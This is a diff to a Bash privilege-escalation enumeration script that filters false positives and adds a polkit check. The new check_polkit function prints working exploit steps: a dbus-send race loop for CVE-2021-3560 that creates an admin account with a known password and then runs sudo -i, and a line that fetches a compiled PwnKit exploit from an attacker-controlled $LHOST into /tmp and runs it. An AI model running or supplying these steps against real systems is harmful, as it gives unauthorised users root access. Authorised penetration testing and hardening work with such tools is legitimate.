@@ -1931,6 +1931,10 @@ _unb64() { printf '%s' "$1" | base64 -d 2>/dev/null || printf '%s' "$1" | base64
 # add_finding SEV "title" "detail" "commands"
 add_finding() {
     local sev="$1" n
+    case "$2" in
+        Credentials\ in*/node_modules*/*|Credentials\ in*/package.json*|Credentials\ in*/package-lock.json*|Credentials\ in*/yarn.lock|Credentials\ in*/composer.lock|Credentials\ in*/mime-db/*|Credentials\ in*/openssl*.cnf|Credentials\ in*/vendor/*)
+            return 0 ;;
+    esac
     case "$sev" in
         CRIT) n=0 ;;
         HIGH) n=1 ;;
@@ -2024,6 +2028,7 @@ check_cve_setuid() {
             v=$("$file" --version 2>/dev/null | grep -oE '[0-9]+\.[0-9]+' | head -1)
             [ -n "$v" ] || return 0
             ver_lt "$v" "0.120" || return 0
+            [ -n "$PKG_MGR" ] && [ -n "$(pkg_owner "$file")" ] && return 0   # check_polkit decides from the package
             oldver "pkexec $v: CVE-2021-4034 (PwnKit), if not backported" ;;
         sudo)
             v=$("$file" --version 2>/dev/null | head -1 | grep -oE '[0-9]+\.[0-9]+\.[0-9]+(p[0-9]+)?' | head -1)
@@ -2039,12 +2044,7 @@ dpkg -l sudo 2>/dev/null || rpm -q sudo 2>/dev/null"
             fi
             ver_lt "$v" "1.9.5p2" || return 0
             if ! ver_lt "$v" "1.8.8" && ver_lt "$v" "1.9.17p1" && { [ -z "$(pkg_owner "$file")" ] || ! pkg_fixed sudo CVE-2025-32462; }; then
-                add_finding MED "sudo $v is in the CVE-2025-32462 range (host option, 1.8.8 to 1.9.17)" \
-                    "$file
-sudo -h <host> makes rules written for another host apply here. It only matters when sudoers
-has a rule limited to a host name other than ALL or this machine." \
-                    "$file --version | head -1
-grep -rnE '^[^#].*[[:space:]][A-Za-z0-9_.-]+[[:space:]]*=' /etc/sudoers /etc/sudoers.d/ 2>/dev/null | grep -v 'ALL[[:space:]]*='"
+                oldver "sudo $v: CVE-2025-32462 (host option; only with a sudoers rule limited to another host)"
             fi
             [ -n "$(pkg_owner "$file")" ] && pkg_fixed sudo CVE-2021-3156 && return 0
             oldver "sudo $v: CVE-2021-3156 (Baron Samedit), if not backported" ;;
@@ -2311,8 +2311,7 @@ ADMIN_MEMBERS=$(for g in sudo wheel admin docker lxd; do
     [ -n "$m" ] && printf '%s: %s; ' "$g" "$m"
 done)
 reuse_hint() {
-    printf 'Passwords get reused. Try it for your own account (%s: su, sudo -l) and for the accounts with a login shell: %s' "$ME" "$LOGIN_USERS"
-    [ -n "$ADMIN_MEMBERS" ] && printf '\nAdmin group members: %s' "$ADMIN_MEMBERS"
+    printf 'Try it with: sudo -l (as %s)  and  su - <user> for: %s' "$ME" "$LOGIN_USERS"
 }
 
 # Resolve a path from a crontab line to a real, writable, regular file.
@@ -2445,7 +2444,27 @@ watch_procs() {
     trap - INT
 
     # ---- summary ----
-    local rep_root="" rep_other="" once_root="" span iv line c
+    local rep_root="" rep_other="" rep_sys="" once_root="" span iv line c
+    # _watch_custom CMD: true when the command runs something that is not part of an
+    # installed package (a script in /root, /home, /opt, /usr/local ...), or cannot be looked at.
+    _watch_custom() {
+        local t seen_path=0
+        case "$1" in \(*\)|\[*\]) return 1 ;; esac
+        for t in $1; do
+            case "$t" in /*) ;; *) continue ;; esac
+            t=${t%%[;|&>]*}
+            case "$t" in /proc/*|/sys/*|/dev/*|/run/*|/user.slice/*) continue ;; esac
+            seen_path=1
+            case "$t" in /root/*|/home/*|/opt/*|/srv/*|/usr/local/*|/tmp/*|/var/tmp/*|/var/www/*|/mnt/*|/data/*) return 0 ;; esac
+            [ -e "$t" ] || continue
+            [ -d "$t" ] && continue
+            is_packaged "$t" || return 0
+        done
+        [ "$seen_path" -eq 1 ] && return 1
+        t=$(command -v "${1%% *}" 2>/dev/null) || return 1
+        case "$t" in /*) is_packaged "$t" && return 1; return 0 ;; esac
+        return 1
+    }
     for key in "${!count[@]}"; do
         c=${count[$key]}; uid=${key%%|*}; cmd=${key#*|}
         if [ "$c" -ge 2 ]; then
@@ -2453,7 +2472,8 @@ watch_procs() {
             _hms ts "${first[$key]}"; line="$c"$'\t'"$iv"$'\t'"$ts"
             _hms ts "${last[$key]}";  line="$line"$'\t'"$ts"$'\t'"$uid"$'\t'"$cmd"
             case "$cmd" in sleep\ *|/bin/sleep\ *|/usr/bin/sleep\ *|\[*\]) continue ;; esac   # a pause or kernel thread is no job
-            if [ "$uid" = "0" ]; then rep_root="$rep_root$line"$'\n'; else rep_other="$rep_other$line"$'\n'; fi
+            if [ "$uid" = "0" ] && ! _watch_custom "$cmd"; then rep_sys="$rep_sys$line"$'\n'
+            elif [ "$uid" = "0" ]; then rep_root="$rep_root$line"$'\n'; else rep_other="$rep_other$line"$'\n'; fi
         elif [ "$uid" = "0" ]; then
             _hms ts "${first[$key]}"; once_root="$once_root$ts  $cmd"$'\n'
         fi
@@ -2481,7 +2501,7 @@ watch_procs() {
             for tok in $cmd; do
                 case "$tok" in /*) ;; *) continue ;; esac
                 tok=${tok%%[;|&>]*}
-                [ -e "$tok" ] || [ -e "$(dirname "$tok")" ] || continue
+                [ -e "$tok" ] || [ -e "$(dirname "$tok")" ] || case "$tok" in /root/*) ;; *) continue ;; esac
                 if r=$(why_writable "$tok"); then
                     any=1; printf '%b\n' "    ${RED}$tok${NC}: $r"
                     echo "      \$ ls -l $tok"
@@ -2494,6 +2514,10 @@ watch_procs() {
                     echo "      run the scan without --watch: it lists these files with what to do next"
                 elif [ -f "$tok" ] && [ ! -r "$tok" ]; then
                     echo "    $tok: not readable by you ($(ls -l "$tok" 2>/dev/null | awk '{print $1, $3":"$4}'))"
+                elif [ ! -e "$tok" ]; then
+                    any=1; echo "    $tok: you cannot see it (private to root). You cannot read what it does;"
+                    echo "      watch what it starts (lines right after it above) and which files change when it runs:"
+                    echo "      \$ find / -xdev -newermt '-3 minutes' -not -path '/proc/*' -not -path '/sys/*' -not -path '/run/*' 2>/dev/null | head -30"
                 fi
             done
         done <<< "$rep_root"
@@ -2503,8 +2527,13 @@ watch_procs() {
         done | sort -u | head -6
     else
         echo
-        echo "  No command was started by root more than once. Watch longer than the job's"
+        echo "  No job of root's own (outside the installed packages) was started more than once. Watch longer than the job's"
         echo "  interval (cron runs at most once a minute; many jobs run every 5 or 10)."
+    fi
+    if [ -n "$rep_sys" ]; then
+        echo
+        printf '%b\n' "${CYAN}━━━ repeated by root, part of the system (packaged programs)${NC}"
+        printf '%s' "$rep_sys" | sort -t"$(printf '\t')" -k1,1nr | awk -F'\t' '{printf "  %sx  %s\n", $1, $6}' | head -12
     fi
     if [ -n "$once_root" ]; then
         echo
@@ -2596,6 +2625,7 @@ triage_setuid() {
     elif id=$(identify_binary "$file" is_suid_exploitable); then
         name=${id%%$'\t'*}; how=${id#*$'\t'}
         funcs=$(is_suid_exploitable "$name")
+        case "$how" in guessed*) is_packaged "$file" && { name=""; how=""; funcs=""; } ;; esac
     fi
     if [ -n "$name" ]; then
         sev=$(sev_for_funcs "$funcs")
@@ -2771,6 +2801,8 @@ if command -v getcap &>/dev/null; then
                 "$file${chow:+
 identified as $cname: $chow}
 $(cap_why "$caps")" "$cmd"
+        elif case "$b" in newuidmap|newgidmap|suexec|suexec2) is_packaged "$file" ;; *) false ;; esac; then
+            :   # shipped like this; they check their own callers
         elif printf '%s' "$caps" | grep -qE '^=|cap_setuid|cap_setgid|cap_dac_|cap_sys_admin|cap_sys_ptrace|cap_sys_module|cap_setfcap|cap_chown|cap_fowner|cap_sys_rawio|cap_bpf|cap_perfmon'; then
             add_finding HIGH "Capability $caps on $b" \
                 "$file
@@ -3582,6 +3614,7 @@ if [ "$IS_ROOT" -eq 0 ]; then
 "
             while IFS= read -r rp; do
                 [ -n "$rp" ] || continue
+                case "$rp" in *.log|*.log.*|*.out|*.txt|*.pid) continue ;; esac
                 if [ -w "$rp" ]; then
                     UCRON_W=1
                     UCRON_DETAIL="${UCRON_DETAIL}    $(ls -ld "$rp" 2>/dev/null)   <- WRITABLE by you
@@ -4332,6 +4365,7 @@ scan_script() {
             if [ "$crs_pk" -eq 0 ] || ! is_packaged "$s"; then
                 crs=$(grep -nE 'tar .*-[a-zA-Z]*x|unzip|curl |wget |\|[[:space:]]*(ba)?sh|eval |sudo -u|su -|runuser|chmod |chown |rsync |scp |mysql|/tmp/|/var/tmp/|/dev/shm|\*|sleep |\$\(|`|cp |mv |ln |git |docker |find .*-exec|xargs|php |python|perl ' "$s" 2>/dev/null \
                     | grep -vE '^[0-9]+:[[:space:]]*#' | head -7 | cut -c1-150)
+                case "$s" in *.conf|*.cnf|*.cfg|*.ini|*.yml|*.yaml|*.json|*.xml|*.toml|*.service) crs="" ;; esac   # a config is not a script
                 if [ -n "$crs" ]; then
                     CRS_N=$((CRS_N + 1))
                     CUSTOM_ROOT_SCRIPTS="${CUSTOM_ROOT_SCRIPTS}$s    (run via: $(printf '%s' "$src" | cut -c1-110))
@@ -4504,6 +4538,72 @@ A .conf file placed here overrides settings of the unit it belongs to." \
 Root picks up whatever is placed here: config drop-ins, hooks, or programs found through its PATH." \
         "ls -ld $(printf '%s' "$CFG_DIRS_W" | head -3 | awk '{printf "%s ", $1}')"
 fi
+
+
+# ============ POLKIT: decided from the installed package ============
+# A version string says little (fixes are backported); the package changelog
+# says whether this build has the fix. Only a build without it is reported.
+check_polkit() {
+    [ "$IS_ROOT" -eq 1 ] && return 0
+    local pkg="" full="" up="" vuln3560=0 vuln4034=0 acct="" pk
+    case "$PKG_MGR" in
+        rpm)  pkg=polkit; full=$(rpm -q --qf '%{VERSION}-%{RELEASE}' polkit 2>/dev/null) || full="" ;;
+        dpkg) for pk in policykit-1 polkitd; do
+                  full=$(dpkg-query -W -f '${Version}' "$pk" 2>/dev/null) && [ -n "$full" ] && { pkg=$pk; break; }
+              done ;;
+        *)    return 0 ;;
+    esac
+    [ -n "$pkg" ] && [ -n "$full" ] || return 0
+    case "$full" in *"not installed"*) return 0 ;; esac
+    up=$(printf '%s' "$full" | sed -E 's/^[0-9]+://; s/-.*//')
+    # CVE-2021-3560: upstream 0.113 to 0.118, and Debian/Ubuntu builds from 0.105-26 on
+    if ! pkg_fixed "$pkg" CVE-2021-3560; then
+        if ! ver_lt "$up" "0.113" && ver_lt "$up" "0.119"; then vuln3560=1; fi
+        if [ "$PKG_MGR" = dpkg ] && [ "$up" = "0.105" ] && dpkg --compare-versions "$full" ge 0.105-26 2>/dev/null; then vuln3560=1; fi
+    fi
+    # CVE-2021-4034 (PwnKit): every pkexec before 0.120 without the patch
+    if [ -u /usr/bin/pkexec ] && ver_lt "$up" "0.120" && ! pkg_fixed "$pkg" CVE-2021-4034; then vuln4034=1; fi
+
+    if [ "$vuln3560" -eq 1 ]; then
+        for acct in /usr/libexec/accounts-daemon /usr/lib/accountsservice/accounts-daemon /usr/libexec/accountsservice/accounts-daemon ""; do
+            [ -n "$acct" ] && [ -x "$acct" ] && break
+        done
+        if [ -n "$acct" ] && command -v dbus-send >/dev/null 2>&1; then
+            add_finding CRIT "polkit $full has no fix for CVE-2021-3560 (any user can create an admin account)" \
+                "package $pkg $full: its changelog does not mention CVE-2021-3560
+accounts-daemon ($acct) and dbus-send are present, which is all it needs
+polkit asks who is calling after the caller has gone, gets an error, and treats that as root.
+Killing dbus-send part-way through the request triggers it; the timing takes a few tries." \
+                "# 1. see how long one call takes (the 'real' time), the kill must land about half-way
+time dbus-send --system --dest=org.freedesktop.Accounts --type=method_call --print-reply /org/freedesktop/Accounts org.freedesktop.Accounts.CreateUser string:gtfo string:gtfo int32:1
+# 2. create the admin user (repeat with another sleep, 0.003 to 0.012, if 'id gtfo' stays empty)
+for i in \$(seq 1 60); do dbus-send --system --dest=org.freedesktop.Accounts --type=method_call --print-reply /org/freedesktop/Accounts org.freedesktop.Accounts.CreateUser string:gtfo string:gtfo int32:1 2>/dev/null & sleep 0.006s; kill \$! 2>/dev/null; id gtfo 2>/dev/null && break; done
+# 3. give it a password the same way
+H=\$(openssl passwd -5 gtfo123); U=\$(id -u gtfo)
+for i in \$(seq 1 60); do dbus-send --system --dest=org.freedesktop.Accounts --type=method_call --print-reply /org/freedesktop/Accounts/User\$U org.freedesktop.Accounts.User.SetPassword string:\"\$H\" string:x 2>/dev/null & sleep 0.006s; kill \$! 2>/dev/null; done
+# 4. log in as that user (password gtfo123) and become root
+su - gtfo
+sudo -i"
+        else
+            add_finding HIGH "polkit $full has no fix for CVE-2021-3560" \
+                "package $pkg $full: its changelog does not mention CVE-2021-3560
+The usual route goes through accounts-daemon and dbus-send; ${acct:+dbus-send is missing}${acct:-accounts-daemon was not found}.
+Any polkit-guarded D-Bus method that can be raced the same way will do." \
+                "$( [ "$PKG_MGR" = rpm ] && echo "rpm -q polkit accountsservice" || echo "dpkg -l $pkg accountsservice | grep '^ii'" )
+busctl list 2>/dev/null | grep -iE 'Accounts|PackageKit' | head"
+        fi
+    fi
+    if [ "$vuln4034" -eq 1 ]; then
+        add_finding "$([ "$vuln3560" -eq 1 ] && echo HIGH || echo CRIT)" "pkexec from polkit $full has no fix for CVE-2021-4034 (PwnKit)" \
+            "package $pkg $full: its changelog does not mention CVE-2021-4034; /usr/bin/pkexec is setuid root
+Local root for any user. It needs a small compiled helper: build it on your own machine if there is no gcc here$(command -v gcc >/dev/null 2>&1 && printf ' (gcc is present here)')." \
+            "ls -l /usr/bin/pkexec
+# on your machine: get a PwnKit proof of concept (searchsploit -m 50689), then
+#   gcc -shared -fPIC ... as its README says, and serve the result:  python3 -m http.server 80
+# here: fetch it into /tmp, chmod +x, run it
+wget http://$LHOST/PwnKit -O /tmp/PwnKit && chmod +x /tmp/PwnKit && /tmp/PwnKit"
+    fi
+}
 
 # ============ INTERPRETER LIBRARIES YOU CAN WRITE (import hijack) ====
 # A module root's scripts import is code root runs. Two ways in: a library
@@ -4679,6 +4779,7 @@ before the real location." \
         "grep -rnE '(PATH|PYTHONPATH|PERL5LIB|LD_LIBRARY_PATH)=' /etc/environment /etc/default /etc/crontab /etc/cron.d /etc/systemd/system 2>/dev/null"
 
     check_writable_libs
+    check_polkit
 fi
 
 # ========================= UNIX SOCKETS ============================
@@ -4697,6 +4798,7 @@ if [ "$IS_ROOT" -eq 0 ]; then
             [ -S "$sk" ] && [ -w "$sk" ] && [ ! -O "$sk" ] && printf '%s\n' "$sk"
         done; } | grep -v '^$' | grep -vE '^/(var/)?run/docker\.sock$|^/var/run/docker/docker\.sock$' | sort -u)
     PS_ALL=$(ps -eo user=,args= 2>/dev/null | cut -c1-240)
+    SK_ROOT_LIST=""
     while IFS= read -r sk; do
         [ -n "$sk" ] || continue
         sk_own=$(stat -c '%U' "$sk" 2>/dev/null)
@@ -4707,12 +4809,19 @@ if [ "$IS_ROOT" -eq 0 ]; then
 process: $sk_proc}${sk_cfg:+
 named in: $sk_cfg}"
         case "$sk" in
-            *docker*.sock*|*containerd*.sock*|*crio.sock|*cri-dockerd*|*podman.sock|*buildkit*.sock|*/lxd/unix.socket|*incus*/unix.socket|*libvirt-sock*|*dockershim.sock)
+            *docker*.sock*|*containerd*.sock*|*crio.sock|*cri-dockerd*|*podman.sock|*buildkit*.sock|*/lxd/unix.socket|*incus*/unix.socket|*dockershim.sock)
                 add_finding CRIT "Writable container/VM runtime socket: $sk" \
                     "$sk_detail
 Whoever can talk to this socket can start containers or VMs as root, the same way as docker.sock." \
                     "ls -l $sk
 id" ;;
+            */libvirt-sock)
+                add_finding MED "libvirt socket is open to you: $sk" \
+                    "$sk_ls
+World-writable is the packaged default; polkit decides who may manage VMs. If the command below
+lists machines without asking for a password, you can define a VM with the host's disk attached." \
+                    "virsh -c qemu:///system list --all" ;;
+            */libvirt-sock-ro|*/libvirt-*|*/virtlo*) ;;
             *)
                 sk_kind=""
                 printf '%s\n%s\n' "$sk" "$sk_proc" | grep -qiE 'tmux|screen' && sk_kind=term
@@ -4749,18 +4858,20 @@ Requests sent straight to a FastCGI/WSGI socket run code as the pool's user, byp
 grep -rnE '^(user|group|listen)' /etc/php/*/fpm/pool.d 2>/dev/null" ;;
                     *)
                         if [ "$sk_root" -eq 1 ]; then
-                            add_finding HIGH "Root-owned Unix socket you can write: $sk" \
-                                "$sk_detail
-Find the program that listens here and what it accepts: a root service on a socket open to you
-is an interface to root." \
-                                "ls -l $sk
-ps -eo user,pid,args | grep -F '$(basename "$sk")'"
+                            SK_ROOT_LIST="${SK_ROOT_LIST}$sk_ls${sk_proc:+   <- $(printf '%s' "$sk_proc" | head -1 | cut -c1-80)}
+"
                         else
                             add_finding MED "Unix socket of user $sk_own that you can write: $sk" "$sk_detail" "ls -l $sk"
                         fi ;;
                 esac ;;
         esac
-    done <<< "$(printf '%s\n' "$SOCKS" | grep -vE '^/(var/)?run/(minissdpd\.sock|NetworkManager/private[a-z-]*)$')"
+    done <<< "$(printf '%s\n' "$SOCKS" | grep -vE '^/(var/)?run/(minissdpd\.sock|NetworkManager/private[a-z-]*)$' \
+        | grep -vE '/gssproxy|/dbus/system_bus_socket$|/lsm/ipc/|kcm-socket$|/sss/pipes/|/rpcbind|/pcscd|/avahi|/cups/|/abrt/|/multipathd|/iscsid|/mcelog|/setroubleshoot|/fwupd|/gdm/|/spice-vdagentd|/vmware|/qemu-ga|/nscd/|/nslcd/|/systemd/|/udev/|/user/[0-9]+/|/chrony|/acpid|/lvm/|/dmeventd|/thd\.socket|/uuidd/|/snapd|/atd|/crond|/sssd|/winbindd|/samba/|/postfix/|/dovecot/|/ModemManager|/wpa_supplicant|/bluetooth|/pulse/|/pipewire|/cockpit|/tuned/|/firewalld|/polkit|/rhsm/|/insights|/pcp/|/dnsmasq|/openvswitch/')"
+    [ -n "$SK_ROOT_LIST" ] && add_finding HIGH "Root-owned Unix sockets you can write" \
+        "$(printf '%s' "$SK_ROOT_LIST" | cap_list 10)
+A root service that listens on a socket open to you is an interface to root: find the program
+and what it accepts. Sockets of common system services are left out." \
+        "ps -eo user,pid,args | grep -vE '\\]\$' | grep -F -- '$(printf '%s' "$SK_ROOT_LIST" | head -1 | awk '{print $NF}' | xargs -r basename 2>/dev/null)'"
 
     # Abstract-namespace sockets have no file permissions at all.
     ABS_SOCKS=$(awk '{print $NF}' /proc/net/unix 2>/dev/null | grep '^@' \
@@ -4886,6 +4997,7 @@ members of $pg: ${pm:-(none listed)}
 Becoming any of these accounts is becoming root." "getent group $pg"
                     fi ;;
                 *sufficient*pam_permit.so*)
+                    case "$svc" in *autologin*|*greeter*|*launch-environment*|*-pin|*-fingerprint|*-smartcard|systemd-user|xserver|ppp|samba|cups) continue ;; esac
                     add_finding CRIT "PAM: $svc accepts everyone (pam_permit is sufficient)" "$pamf: $pl" "cat $pamf" ;;
                 *pam_listfile.so*)
                     case "$pl" in *sufficient*|*'success='*) ;; *) continue ;; esac
@@ -5547,7 +5659,9 @@ if [ "$IS_ROOT" -eq 0 ]; then
         -o -name '.google_authenticator' \) -o -type d \( -name '.password-store' -o -name '.gnupg' -o -name '.mozilla' -o -name '.aws' \
         -o -name '.kube' -o -name '.azure' -o -name '.docker' \) \) \
         ! -path '/etc/ssl/*' ! -path '/usr/local/lib/*' ! -path '*/node_modules/*' ! -path '/etc/apt/*' ! -path '/usr/share/*' \
-        ! -path "$HOME/.gnupg" -exec ls -ld {} + 2>/dev/null | grep -vE '/trusted\.gpg|/keyrings/|/apt/' | head -20)
+        ! -path "$HOME/.gnupg" ! -path "$HOME/.gnupg/*" ! -path '/etc/pki/*' ! -path '/etc/skel/*' ! -path '/etc/insights-client/*' \
+        ! -path '/etc/crypto-policies/*' ! -path '/etc/rhsm/*' ! -path '/etc/yum*' ! -path '/etc/dnf/*' ! -path '/etc/ca-certificates/*' \
+        -exec ls -ld {} + 2>/dev/null | grep -vE '/trusted\.gpg|/keyrings/|/apt/' | head -20)
     if [ -n "$STORES" ]; then
         ST_SEV=MED
         printf '%s\n' "$STORES" | awk -v me="$ME" '$3 != me' | grep -q . && ST_SEV=HIGH
@@ -5638,7 +5752,12 @@ if [ "$IS_ROOT" -eq 0 ]; then
         lrp=$(ps -eo user=,args= 2>/dev/null | awk '$1=="root"' | grep -E '[l]ogrotate' | head -2 | cut -c1-150)
         lrd=$( { find "$HOME" -maxdepth 4 -xdev -type f -name '*.log*' 2>/dev/null | sed 's#/[^/]*$##'
                  printf '%s\n' "$WDIRS" | awk '{print $NF}' | while IFS= read -r wd; do ls "$wd"/*.log >/dev/null 2>&1 && printf '%s\n' "$wd"; done; } | sort -u | head -5 | tr '\n' ' ')
-        if [ -n "$v" ] && ! ver_lt "3.18.0" "$v" && [ -n "$lrd" ]; then
+        lrhit=""
+        for d in $lrd; do grep -rqsF -- "$d/" /etc/logrotate.conf /etc/logrotate.d 2>/dev/null && lrhit="$lrhit$d "; done
+        if [ -n "$v" ] && ! ver_lt "3.18.0" "$v" && [ -n "$lrd" ] && [ -z "$lrhit" ]; then
+            oldver "logrotate $v: logrotten race, only if root rotates a log in a directory you control (none found in /etc/logrotate.d)"
+        elif [ -n "$v" ] && ! ver_lt "3.18.0" "$v" && [ -n "$lrd" ]; then
+            lrd="$lrhit"
             vnote "logrotate $v (3.18.0 and older): rotation of a log in a directory you control is a race that plants a root-owned file elsewhere (logrotten). Log directories you control: $lrd${lrp:+
     root runs it: $lrp}"
         fi
@@ -5666,7 +5785,7 @@ if [ "$IS_ROOT" -eq 0 ]; then
         "$(printf '%s' "$VULN" | grep -v '^$' | sed 's/^/  /')
 Compared by version string only. Distributions backport fixes without changing it, so confirm
 against the package changelog before relying on any of these." \
-        "dpkg -l needrestart runc snapd sudo policykit-1 2>/dev/null | grep '^ii'
+        "$(case "$PKG_MGR" in rpm) echo "rpm -q logrotate runc sudo polkit 2>/dev/null" ;; *) echo "dpkg -l needrestart runc snapd sudo policykit-1 logrotate 2>/dev/null | grep '^ii'" ;; esac)
 uname -a"
 fi
 
@@ -6240,17 +6359,18 @@ done < <(sort -t'|' -k1,1n -k3,3 "$FINDINGS")
 
 # ---------------- copy-paste block: commands only ----------------
 HAS_CMDS=$(while IFS='|' read -r n sev t64 d64 c64; do
-    [ -n "$(_unb64 "$c64")" ] && { echo x; break; }
+    [ "$n" -le 1 ] && [ -n "$(_unb64 "$c64")" ] && { echo x; break; }
 done < "$FINDINGS")
 
 if [ -n "$HAS_CMDS" ]; then
     echo ""
-    echo -e "${BOLD}${CYAN}━━━ COPY-PASTE ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
+    echo -e "${BOLD}${CYAN}━━━ COPY-PASTE (CRITICAL and HIGH only) ━━━━━━━━━━━━━━━${NC}"
     echo ""
     IDX=0
     while IFS='|' read -r n sev t64 d64 c64; do
         cmds=$(_unb64 "$c64")
         [ -n "$cmds" ] || continue
+        [ "$n" -le 1 ] || continue     # the rest have their commands next to the finding
         IDX=$((IDX+1))
         printf '# [%s] %s\n' "$sev" "$(_unb64 "$t64")"
         printf '%s\n\n' "$cmds"
